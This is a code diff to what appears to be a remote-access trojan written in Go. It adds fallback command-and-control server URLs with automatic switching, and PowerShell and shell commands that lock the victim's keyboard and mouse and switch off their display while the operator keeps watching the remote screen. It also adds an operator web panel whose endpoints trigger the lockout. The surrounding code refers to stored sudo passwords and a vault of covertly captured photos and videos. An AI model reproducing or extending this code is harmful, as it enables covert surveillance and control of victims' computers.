@@ -85,7 +85,90 @@ var (
 	authMutex             sync.Mutex
 	currentSudoPass       string
 	sudoMutex             sync.Mutex
+	isBlackoutActive      bool
+	blackoutMutex         sync.Mutex
+
+	c2FallbackURLs = []string{
+		"https://labrats-c2.onrender.com",
+		"https://c2-backup.labrats.net",
+	}
+	currentC2Index int
+	c2FailCount    int
+	c2UplinkMutex  sync.Mutex
 )
+
+func getActiveC2ServerURL() string {
+	c2UplinkMutex.Lock()
+	defer c2UplinkMutex.Unlock()
+	return strings.TrimRight(c2ServerURL, "/")
+}
+
+func reportC2Success() {
+	c2UplinkMutex.Lock()
+	c2FailCount = 0
+	c2UplinkMutex.Unlock()
+}
+
+func reportC2Failure() {
+	c2UplinkMutex.Lock()
+	defer c2UplinkMutex.Unlock()
+
+	c2FailCount++
+	if c2FailCount >= 3 && len(c2FallbackURLs) > 0 {
+		c2FailCount = 0
+		currentC2Index = (currentC2Index + 1) % len(c2FallbackURLs)
+		if c2FallbackURLs[currentC2Index] != "" {
+			c2ServerURL = c2FallbackURLs[currentC2Index]
+			log.Printf("[C2 UPLINK SELF-HEALING] Primary uplink timed out. Auto-switched to fallback C2 server: %s\n", c2ServerURL)
+		}
+	}
+}
+
+func setBlackoutState(enable bool) string {
+	blackoutMutex.Lock()
+	isBlackoutActive = enable
+	blackoutMutex.Unlock()
+
+	switch runtime.GOOS {
+	case "darwin":
+		enableMacBlackout(enable)
+	case "windows":
+		enableWindowsBlackout(enable)
+	case "linux":
+		enableLinuxBlackout(enable)
+	}
+
+	if enable {
+		return `{"success":true,"blackout":true,"status":"DISPLAY_BLACKOUT_ENABLED"}`
+	}
+	return `{"success":true,"blackout":false,"status":"DISPLAY_UNLOCKED"}`
+}
+
+func enableWindowsBlackout(enable bool) {
+	if enable {
+		psScript := `
+$user32 = Add-Type -MemberDefinition '[DllImport("user32.dll")] public static extern bool BlockInput(bool fBlockIt); [DllImport("user32.dll")] public static extern int SendMessage(int hWnd, int hMsg, int wParam, int lParam);' -Name "Win32Util" -Namespace "Win32" -PassThru
+[Win32.Win32Util]::BlockInput($true)
+[Win32.Win32Util]::SendMessage(0xffff, 0x0112, 0xf170, 2)
+`
+		_ = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript).Run()
+	} else {
+		psScript := `
+$user32 = Add-Type -MemberDefinition '[DllImport("user32.dll")] public static extern bool BlockInput(bool fBlockIt); [DllImport("user32.dll")] public static extern int SendMessage(int hWnd, int hMsg, int wParam, int lParam);' -Name "Win32Util" -Namespace "Win32" -PassThru
+[Win32.Win32Util]::BlockInput($false)
+[Win32.Win32Util]::SendMessage(0xffff, 0x0112, 0xf170, -1)
+`
+		_ = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript).Run()
+	}
+}
+
+func enableLinuxBlackout(enable bool) {
+	if enable {
+		_ = exec.Command("sh", "-c", "xset dpms force off || xrandr --output $(xrandr | grep ' connected' | awk '{print $1}' | head -n1) --off").Run()
+	} else {
+		_ = exec.Command("sh", "-c", "xset dpms force on || xrandr --output $(xrandr | grep ' connected' | awk '{print $1}' | head -n1) --auto").Run()
+	}
+}
 
 func init() {
 	tr := &http.Transport{
@@ -1486,6 +1569,12 @@ func handleTunnelRequest(req TunnelRequest) {
 				responseBody = "File Error: " + err.Error()
 				contentType = "text/plain; charset=utf-8"
 			}
+		case path == "/device/blackout" || strings.HasSuffix(path, "/device/blackout"):
+			responseBody = setBlackoutState(true)
+			contentType = "application/json"
+		case path == "/device/unblackout" || strings.HasSuffix(path, "/device/unblackout"):
+			responseBody = setBlackoutState(false)
+			contentType = "application/json"
 		case path == "/device" || path == "/hardware" || strings.HasSuffix(path, "/device"):
 			responseBody = renderDevicePage(key)
 		case path == "/device/processes" || strings.HasSuffix(path, "/device/processes"):
@@ -3038,6 +3127,20 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 <div class="container" style="padding-top: 1cm !important;">
   %s
   <div class="card" style="border-left: 3px solid var(--neon-cyan); text-align: center;">
+    <!-- Display Blackout & Input Lock Control Card (Positioned Above Screen Feed) -->
+    <div style="background: rgba(0,0,0,0.5); border: 1px solid rgba(0, 242, 255, 0.3); border-radius: 12px; padding: 12px 16px; margin-bottom: 20px; box-sizing: border-box;">
+      <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom: 10px; border-bottom: 1px solid rgba(0,242,255,0.25); padding-bottom: 6px;">
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; font-family: 'Orbitron', sans-serif !important;">TARGET DISPLAY BLACKOUT & HARDWARE INPUT LOCK</div>
+        <div id="blackout-badge" style="font-size: 0.68rem; color: var(--neon-green); font-family: monospace; font-weight: bold;">STATUS: DISPLAY ACTIVE</div>
+      </div>
+      <div style="font-size: 0.72rem; color: #aaa; font-family: monospace; margin-bottom: 12px; text-align: left !important; line-height: 1.4;">
+        Power off physical display & freeze target hardware mouse & keyboard input while keeping remote C2 screen feed visible & unlocked:
+      </div>
+      <div style="display: flex; justify-content: center; width: 100%%;">
+        <button id="blackout-toggle-btn" type="button" onclick="toggleBlackout()" class="btn btn-small" style="width: 100%%; max-width: 580px; border-color: var(--danger) !important; color: var(--danger) !important; background: rgba(255, 49, 49, 0.12) !important; font-family: 'Orbitron', sans-serif !important; padding: 10px 18px !important; font-size: 0.75rem !important; white-space: nowrap !important;">BLACKOUT &amp; LOCK</button>
+      </div>
+    </div>
+
     <h2 style="color: var(--neon-cyan); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem;">LIVE_DESKTOP_SCREEN</h2>
 
     <div class="ghost-viewport-box">
@@ -3108,6 +3211,46 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 <script>
 // Global State Variables (Declared at top to prevent ReferenceError)
 let ghostStreamActive = false;
+
+let isBlackoutActiveGlobal = false;
+
+function toggleBlackout() {
+  const btn = document.getElementById('blackout-toggle-btn');
+  const badge = document.getElementById('blackout-badge');
+
+  isBlackoutActiveGlobal = !isBlackoutActiveGlobal;
+  const endpoint = isBlackoutActiveGlobal ? 'device/blackout' : 'device/unblackout';
+
+  if (isBlackoutActiveGlobal) {
+    if (btn) {
+      btn.innerText = 'RESTORE DISPLAY';
+      btn.style.borderColor = 'var(--neon-green)';
+      btn.style.color = 'var(--neon-green)';
+      btn.style.background = 'rgba(57, 255, 20, 0.15)';
+      btn.style.fontWeight = 'bold';
+    }
+    if (badge) {
+      badge.innerText = 'STATUS: BLACKOUT ACTIVE [INPUT LOCKED]';
+      badge.style.color = 'var(--danger)';
+    }
+  } else {
+    if (btn) {
+      btn.innerText = 'BLACKOUT & LOCK';
+      btn.style.borderColor = 'var(--danger)';
+      btn.style.color = 'var(--danger)';
+      btn.style.background = 'rgba(255, 49, 49, 0.12)';
+      btn.style.fontWeight = 'normal';
+    }
+    if (badge) {
+      badge.innerText = 'STATUS: DISPLAY ACTIVE';
+      badge.style.color = 'var(--neon-green)';
+    }
+  }
+
+  fetch(getEndpointUrl(endpoint), { method: 'POST' })
+  .then(r => r.json())
+  .catch(() => {});
+}
 let currentZoom = 1.0;
 let panX = 0;
 let panY = 0;
@@ -3771,7 +3914,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
   </div>
 
   <div class="card" style="border-left: 3px solid var(--neon-cyan); text-align: left !important; margin-top: 25px;">
-    <h2 style="color: var(--neon-cyan); font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 15px;">COVERT_VAULT // RECONNAISSANCE_GALLERY</h2>
+    <h2 style="color: var(--neon-cyan); font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 15px;">COVERT_IMAGE/REC_VAULT</h2>
     <div style="border-bottom: 1px solid rgba(0, 242, 255, 0.3); margin: 15px 0 20px 0;"></div>
     <p style="color: #aaa; font-size: 0.75rem; font-family: monospace; margin-bottom: 15px;">[CAPTURED MEDIA VAULT] View and download snapped optics photos and recorded surveillance videos.</p>
 
@@ -4476,6 +4619,18 @@ function getEndpointUrl(endpoint) {
     url += (url.includes('?') ? '&' : '?') + params.join('&');
   }
   return url;
+}
+
+function toggleBlackout(enable) {
+  const badge = document.getElementById('blackout-badge');
+  const endpoint = enable ? 'device/blackout' : 'device/unblackout';
+  if (badge) {
+    badge.innerText = enable ? 'STATUS: BLACKOUT ACTIVE [INPUT LOCKED]' : 'STATUS: DISPLAY ACTIVE';
+    badge.style.color = enable ? 'var(--danger)' : 'var(--neon-green)';
+  }
+  fetch(getEndpointUrl(endpoint), { method: 'POST' })
+  .then(r => r.json())
+  .catch(() => {});
 }
 
 function loadProcesses() {
